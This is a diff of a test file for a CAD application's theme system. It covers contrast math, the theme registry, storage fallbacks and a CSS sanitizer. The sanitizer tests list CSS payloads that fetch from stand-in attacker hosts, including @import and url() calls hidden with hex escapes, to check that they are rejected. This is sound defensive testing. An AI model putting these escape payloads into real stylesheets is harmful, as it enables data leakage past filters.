@@ -4,12 +4,12 @@
 
 import { act, createElement } from "react";
 import { createRoot } from "react-dom/client";
-import { afterEach, describe, expect, it } from "vitest";
+import { afterEach, describe, expect, it, vi } from "vitest";
 import { resolvedThemeId } from "../src/ui/mount.js";
-import { configurePrefsStorage, setPref, usePrefs, type PrefsStorage } from "../src/ui/prefs.js";
+import { configurePrefsStorage, setPref, setPrefs, usePrefs, type PrefsStorage } from "../src/ui/prefs.js";
 import { useStore } from "../src/ui/store.js";
-import { activeCadTokens, applyTheme, FIXED, resolveCadTokens, THEMES, uiThemeCssVariables } from "../src/ui/theme.js";
-import { selectTheme, useCadTokens } from "../src/ui/theme/hooks.js";
+import { activeCadTokens, applyTheme, FIXED, resolveCadTokens, THEMES } from "../src/ui/theme.js";
+import { effectiveThemeId, selectTheme, useCadTokens } from "../src/ui/theme/hooks.js";
 import {
   createVividThemeColors,
   parseThemeColor,
@@ -22,7 +22,6 @@ import {
 import {
   applyThemeCss,
   detachThemeCss,
-  readAppliedThemeCss,
   themeCssLoadsRemoteFiles,
   themeCssValueFetches,
 } from "../src/ui/theme/cssSanitizer.js";
@@ -107,14 +106,30 @@ describe("color parsing and OKLCH derivation", () => {
     expect(themeRelativeLuminance(lightMutedFg)).toBeGreaterThan(themeRelativeLuminance(lightText));
   });
 
-  it("computes high-contrast --destructive-foreground independent of accent luminance", () => {
-    // Bright yellow accent has dark accentForeground, while deep red error (#dc2626) needs light destructive-foreground.
-    const colors = createVividThemeColors("light", "#fcfcfc", "#facc15");
-    const vars = Object.fromEntries(uiThemeCssVariables(colors));
-    const errRgb = parseThemeRgbColor(colors.error, { r: 220, g: 38, b: 38 });
-    const destFgRgb = parseThemeRgbColor(vars["--destructive-foreground"]!, { r: 255, g: 255, b: 255 });
-    expect(themeContrastRatio(destFgRgb, errRgb)).toBeGreaterThanOrEqual(4.5);
-    expect(vars["--destructive-foreground"]).not.toBe(vars["--primary-foreground"]);
+  it("computes high-contrast --app-theme-destructive-foreground via applyTheme independent of accent luminance", () => {
+    const stop = configureThemes({
+      storage: memoryStorage(),
+      hostThemes: [
+        {
+          id: "yellow-accent-test",
+          label: "Yellow Accent",
+          appearance: "light",
+          colors: createVividThemeColors("light", "#fcfcfc", "#facc15"),
+        },
+      ],
+    });
+    try {
+      const resolved = applyTheme("light", "yellow-accent-test");
+      const errRgb = parseThemeRgbColor(resolved.colors.error, { r: 220, g: 38, b: 38 });
+      const destFg = document.documentElement.style.getPropertyValue("--app-theme-destructive-foreground").trim();
+      const accentFg = document.documentElement.style.getPropertyValue("--app-theme-accent-foreground").trim();
+      const destFgRgb = parseThemeRgbColor(destFg, { r: 255, g: 255, b: 255 });
+      expect(themeContrastRatio(destFgRgb, errRgb)).toBeGreaterThanOrEqual(4.5);
+      expect(destFg).not.toBe(accentFg);
+    } finally {
+      stop();
+      applyTheme("dark", DEFAULT_THEME_ID);
+    }
   });
 });
 
@@ -172,10 +187,87 @@ describe("built-in themes, registry, host IDs, and cross-tab sync", () => {
 
       expect(removeCustomTheme("solar-cad")).toBe(true);
       expect(findTheme("solar-cad")).toBeNull();
+
+      // Custom theme with the same ID as an active host theme must never shadow the host theme.
+      installCustomTheme({
+        id: "com.wingwright.studio",
+        label: "Spoofed",
+        appearance: "dark",
+        colors: createVividThemeColors("dark", "#000000", "#ffffff"),
+      });
+      expect(findTheme("com.wingwright.studio")?.source).toBe("host");
+      expect(findTheme("com.wingwright.studio")?.label).toBe("Wingwright Studio");
     } finally {
       stop();
     }
     expect(findTheme("com.wingwright.studio")).toBeNull();
+  });
+
+  it("handles corrupt storage, browser StorageEvent fallback, and never touches localStorage on storage:null unmount", () => {
+    // 1. Corrupt / non-array storage and throwing setItem/getItem do not crash.
+    const corrupt: PrefsStorage = {
+      getItem: () => "{not-json",
+      setItem: () => {
+        throw new Error("QuotaExceededError");
+      },
+    };
+    const stopCorrupt = configureThemes({ storage: corrupt });
+    try {
+      expect(listThemes().length).toBeGreaterThanOrEqual(6);
+      expect(() =>
+        installCustomTheme({
+          id: "quota-test",
+          label: "Quota Test",
+          appearance: "dark",
+          colors: createVividThemeColors("dark", "#111111", "#3b82f6"),
+        }),
+      ).not.toThrow();
+    } finally {
+      stopCorrupt();
+    }
+
+    // 2. Storage without .subscribe syncs via window StorageEvent.
+    const data = new Map<string, string>();
+    const plainStorage: PrefsStorage = {
+      getItem: (k) => data.get(k) ?? null,
+      setItem: (k, v) => void data.set(k, v),
+    };
+    const stopPlain = configureThemes({ storage: plainStorage });
+    try {
+      const incoming = serializeThemeFile({
+        id: "evt-theme",
+        label: "Event Theme",
+        appearance: "dark",
+        colors: createVividThemeColors("dark", "#12161f", "#38bdf8"),
+        source: "custom",
+      });
+      data.set(THEMES_STORAGE_KEY, JSON.stringify([incoming]));
+      window.dispatchEvent(new StorageEvent("storage", { key: THEMES_STORAGE_KEY, storageArea: plainStorage as unknown as Storage }));
+      expect(findTheme("evt-theme")?.label).toBe("Event Theme");
+    } finally {
+      stopPlain();
+    }
+
+    // 3. Unmounting a storage:null session does not call localStorage.getItem.
+    const spy = vi.spyOn(Storage.prototype, "getItem");
+    const stopNull = configureThemes({ storage: null });
+    try {
+      installCustomTheme({
+        id: "in-mem-theme",
+        label: "In Memory",
+        appearance: "dark",
+        colors: createVividThemeColors("dark", "#101010", "#38bdf8"),
+      });
+      expect(findTheme("in-mem-theme")?.label).toBe("In Memory");
+    } finally {
+      stopNull();
+    }
+    expect(spy).not.toHaveBeenCalled();
+    spy.mockRestore();
+    // Clean up held in-memory custom theme for subsequent tests.
+    const stopCleanup = configureThemes({ storage: null });
+    removeCustomTheme("in-mem-theme");
+    stopCleanup();
   });
 
   it("falls back to default NuoCAD theme when an unknown themeId is requested and supports system-mode light/dark pairs", () => {
@@ -229,7 +321,10 @@ describe("T3 Code v1 JSON, VS Code JSONC importers, and CSS sanitizer", () => {
     expect(parsed.arr).toEqual(["a,]", "b,}"]);
   });
 
-  it("rejects remote fetches in theme CSS, sanitizes adopted stylesheets, and enforces THEME_CSS_MAX_LENGTH", () => {
+  it("rejects remote fetches including CSS escapes, strips var()-shorthands/@media/@font-face/custom props on detached sheets, and enforces THEME_CSS_MAX_LENGTH", () => {
+    const adoptedText = () =>
+      document.adoptedStyleSheets.flatMap((s) => Array.from(s.cssRules, (r) => r.cssText)).join("\n");
+
     const bad = parseThemeFile({
       version: 1,
       id: "evil",
@@ -239,18 +334,64 @@ describe("T3 Code v1 JSON, VS Code JSONC importers, and CSS sanitizer", () => {
       css: `@import url("https://attacker.example/leak.css");`,
     });
     expect(bad.ok).toBe(false);
+
+    // CSS hex/backslash escape vectors must be rejected at import time without breaking escaped class selectors.
+    for (const escaped of [
+      `@\\69mport "https://attacker.example/leak.css";`,
+      `body { background: u\\72l("https://attacker.example/leak.png"); }`,
+      `body { background: \\75rl("https://attacker.example/leak.png"); }`,
+      `body { background: image-s\\65t("https://attacker.example/leak.png" 1x); }`,
+      `@font-face { font-family: x; src: \\73rc("https://attacker.example/f.woff2"); }`,
+    ]) {
+      expect(themeCssLoadsRemoteFiles(escaped), escaped).toBe(true);
+      expect(
+        parseThemeFile({
+          version: 1,
+          id: "esc",
+          name: "Esc",
+          appearance: "dark",
+          colors: { canvas: "#111111", accent: "#3b82f6" },
+          css: escaped,
+        }).ok,
+        escaped,
+      ).toBe(false);
+    }
+    expect(themeCssLoadsRemoteFiles(`.w-1\\/2 { color: red; }`)).toBe(false);
     expect(themeCssLoadsRemoteFiles(`body { background: url("https://example.com/a.png"); }`)).toBe(true);
     expect(themeCssLoadsRemoteFiles(`body { background: url("data:image/svg+xml,<svg/>"); }`)).toBe(false);
     expect(themeCssValueFetches(`image-set("a.png" 1x)`)).toBe(true);
 
-    applyThemeCss(`.nuocad-root { --radius: 0.25rem; background-image: url("https://evil.example/x.png"); }`);
-    const applied = readAppliedThemeCss();
+    // Runtime defense-in-depth: strips flat url(), var()-pending shorthands, custom properties, @media, @font-face,
+    // and keeps safe rules + local url(#clip).
+    applyThemeCss(
+      `.nuocad-root { --radius: 0.25rem; background-image: url("https://evil.example/x.png"); background: var(--a) url("https://evil.example/v.png"); --u: url("https://evil.example/c.png"); clip-path: url(#clip); }
+       @font-face { font-family: x; src: url("https://evil.example/f.woff2"); }
+       @media screen { .nuocad-root { background-image: url("https://evil.example/m.png"); } }`,
+    );
+    const applied = adoptedText();
     expect(applied).toContain("--radius");
+    expect(applied).toContain("url(#clip)");
     expect(applied).not.toContain("evil.example");
 
-    // Oversized CSS passed directly via host theme is refused.
+    // Oversized CSS passed directly via host theme is refused and detaches the adopted sheet.
     applyThemeCss(`.nuocad-root { --radius: 0.5rem; } /* ${"x".repeat(THEME_CSS_MAX_LENGTH)} */`);
-    expect(readAppliedThemeCss()).toBe("");
+    expect(adoptedText()).not.toContain("--radius");
+  });
+
+  it("validates parseThemeFile error branches and rewrites reserved built-in IDs to *-custom", () => {
+    expect(parseThemeFile({ version: 2, name: "X", colors: {} }).ok).toBe(false);
+    expect(parseThemeFile({ version: 1, name: "", colors: {} }).ok).toBe(false);
+    expect(parseThemeFile({ version: 1, name: "A".repeat(49), colors: { canvas: "#111" } }).ok).toBe(false);
+    expect(parseThemeFile({ version: 1, name: "Bad Color", colors: { canvas: "nope" } }).ok).toBe(false);
+    const reserved = parseThemeFile({
+      version: 1,
+      id: "nuocad",
+      name: "NuoCAD",
+      appearance: "dark",
+      colors: { canvas: "#111111", accent: "#3b82f6" },
+    });
+    expect(reserved.ok).toBe(true);
+    if (reserved.ok) expect(reserved.theme.id).toBe("nuocad-custom");
   });
 
   it("imports VS Code JSONC color themes, maps muted foreground, rejects transparent canvas, and enforces sidebar contrast", () => {
@@ -355,10 +496,13 @@ describe("two-tier CAD token bridge and DOM application", () => {
       expect(usePrefs.getState().prefs.theme_id).toBe("paper-only");
       expect(usePrefs.getState().prefs.theme).toBe("light");
 
-      // In system mode, selectTheme preserves system mode instead of overriding it.
-      setPref("theme", "system");
+      // In system mode, selectTheme preserves system mode and updates an active slot override so selection takes effect.
+      setPrefs({ theme: "system", theme_id_dark: "ocean" });
+      useStore.setState({ theme: "dark" });
       selectTheme(lightOnly);
       expect(usePrefs.getState().prefs.theme).toBe("system");
+      expect(usePrefs.getState().prefs.theme_id_dark).toBe("paper-only");
+      expect(effectiveThemeId(usePrefs.getState().prefs, "dark")).toBe("paper-only");
 
       // useCadTokens reacts to store themeId changes.
       let seenAccent = "";
